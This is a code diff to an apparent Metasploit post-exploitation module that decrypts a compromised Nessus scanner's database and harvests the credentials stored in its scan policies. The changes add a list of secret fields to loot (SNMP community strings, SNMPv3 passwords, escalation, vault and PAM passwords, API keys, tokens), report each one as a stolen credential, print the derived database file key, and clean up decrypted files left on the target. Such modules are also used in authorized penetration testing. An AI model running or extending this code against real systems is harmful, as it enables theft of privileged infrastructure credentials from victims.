@@ -37,11 +37,42 @@ class MetasploitModule < Msf::Post
     'HTTPS' => [443, 'https'],
     'FTP' => [21, 'ftp'],
     'Telnet' => [23, 'telnet'],
+    'telnet/rsh/rexec' => [23, 'telnet'],
     'Database' => [3306, 'database'],
     'Cloud' => [443, 'cloud'],
     'SNMP' => [161, 'snmp'],
+    'SNMPv1/v2c' => [161, 'snmp'],
     'SNMPv3' => [161, 'snmp']
   }.freeze
+
+  # named CredentialsData fields (beyond the classic username/password
+  # shape) that carry a secret: each one is reported as its own password
+  # credential with the field name riding as the auth_method label.
+  # Verified against the scanner's own credentials.json catalog and a
+  # 10.12 lab database; fields not listed here are never discarded - they
+  # print in the per-credential fields table and ship in the creds loot
+  SECRET_FIELDS = %w[
+    auth_password
+    privacy_password
+    community_string
+    escalation_password
+    private_key_passphrase
+    w_laps_password
+    oracle_wallet_password
+    thycotic_password
+    vault_password
+    pam_password
+    lieberman_pam_password
+    secret_key
+    client_secret
+    clientsecret
+    api_key
+    token
+  ].freeze
+
+  # fields already surfaced by the classic credential shape (and the
+  # ssh-key lane) - excluded from the extra-fields table
+  PRIMARY_FIELDS = %w[username password auth_method domain private_key_contents ssh_key].freeze
 
   def initialize(info = {})
     super(
@@ -63,7 +94,11 @@ class MetasploitModule < Msf::Post
           PASSWD table whose secret derives the per-install file key via
           RC4[0::8]; global.db + its WAL then decrypt block-by-block and
           UserApiKeys rows, the PASSWD secret and the file key are
-          reported. The FILES action additionally decrypts the looted
+          reported. Policy credential harvest keeps every named field the
+          scanner stores (SNMPv3 auth/privacy passwords, SNMP community
+          strings, escalation and vault passwords), so secrets that live
+          outside the classic username/password shape are not lost. The
+          FILES action additionally decrypts the looted
           files OPERATOR-SIDE in Ruby (works when transfers are small
           enough; large DBs are covered by the on-target lane).
 
@@ -181,7 +216,10 @@ class MetasploitModule < Msf::Post
     return if @db_tmp_dir.to_s.empty?
 
     vprint_status("Removing decrypted artifacts staged in #{@db_tmp_dir}")
-    cmd_exec("rm -rf #{@db_tmp_dir}")
+    # the extractor's tempfile.mkdtemp() honors TMPDIR, so the path can
+    # contain spaces - rm_rf escapes it (shell) or uses the filesystem
+    # API (meterpreter) instead of splitting on raw cmd_exec arguments
+    rm_rf(@db_tmp_dir)
     @db_tmp_dir = nil
   end
 
@@ -307,6 +345,7 @@ class MetasploitModule < Msf::Post
                       db_plain, 'global.db.sqlite', 'Nessus global.db DECRYPTED (offline)')
     print_good("global.db decrypted operator-side -> #{loot}")
     print_status("PASSWD secret: #{secret}")
+    print_status("global.db file key: #{file_key[0, 16].unpack1('H*')}")
 
     wal_plain = +''
     wal = read_file_b64("#{@nessus_dir}/var/nessus/global.db-wal").to_s
@@ -587,6 +626,11 @@ class MetasploitModule < Msf::Post
     @reports_decrypted = true unless (db['reports_decrypted'] || []).empty?
     @report_xml = db['report_xml'] || []
     @db_tmp_dir = db['tmp_dir'] if db['tmp_dir']
+    # keep the extractor's full per-credential field maps in the creds
+    # loot JSON so nothing harvested is dropped, even for rows whose
+    # classic username/password shape is empty (SNMPv3, SNMP v1/v2c)
+    report['policy_fields'] = db['creds'] unless (db['creds'] || []).empty?
+
     (db['creds'] || []).each do |row|
       # key-based policy credentials report as SSH keys, never as
       # blank-password credentials
@@ -594,11 +638,29 @@ class MetasploitModule < Msf::Post
         report['ssh_keys'] ||= []
         report['ssh_keys'] << row['ssh_key'] unless report['ssh_keys'].include?(row['ssh_key'])
       end
-      next if row['password'].to_s.empty?
 
-      report['creds'] ||= []
-      unless report['creds'].any? { |r| r['service'] == row['service'] && r['username'] == row['username'] && r['password'] == row['password'] }
-        report['creds'] << row
+      # most secrets live in named CredentialsData fields (SNMPv3 auth/
+      # privacy passwords, community strings, escalation and vault
+      # passwords...), not in the primary password: report each one as
+      # its own credential
+      cred_rows = [row]
+      (row['fields'] || {}).each do |fname, value|
+        next unless SECRET_FIELDS.include?(fname)
+        next if value.to_s.empty?
+
+        cred_rows << {
+          'service' => row['service'], 'auth_method' => fname,
+          'username' => row['username'], 'password' => value,
+          'domain' => row['domain'], 'pid' => 'db'
+        }
+      end
+      cred_rows.each do |cred|
+        next if cred['password'].to_s.empty?
+
+        report['creds'] ||= []
+        unless report['creds'].any? { |r| r['service'] == cred['service'] && r['username'] == cred['username'] && r['password'] == cred['password'] }
+          report['creds'] << cred
+        end
       end
     end
     if (pcount = db['policies_decrypted'])
@@ -627,6 +689,28 @@ class MetasploitModule < Msf::Post
     )
     creds.each { |cred| report_password_cred(cred, tbl) }
     print_good(tbl.to_s) unless tbl.rows.empty?
+
+    # named credential fields that did not become credentials themselves
+    # (algorithms, ports, vault hosts, kdc addresses...) are still context
+    # the extractor harvested - print them so nothing is silently
+    # dropped; long values are truncated here, full values ride in the
+    # creds.json loot above
+    field_tbl = Rex::Text::Table.new(
+      'Header' => 'Nessus Policy Credential Fields',
+      'Indent' => 1,
+      'Columns' => ['Service', 'User', 'Field', 'Value']
+    )
+    (report['policy_fields'] || []).each do |row|
+      (row['fields'] || {}).each do |fname, value|
+        next if value.to_s.empty?
+        next if PRIMARY_FIELDS.include?(fname) || SECRET_FIELDS.include?(fname)
+
+        shown = value.to_s
+        shown = shown[0, 57] + '...' if shown.length > 60
+        field_tbl << [row['service'], row['username'], fname, shown]
+      end
+    end
+    print_good(field_tbl.to_s) unless field_tbl.rows.empty?
 
     key_tbl = Rex::Text::Table.new(
       'Header' => 'Nessus SSH Keys',
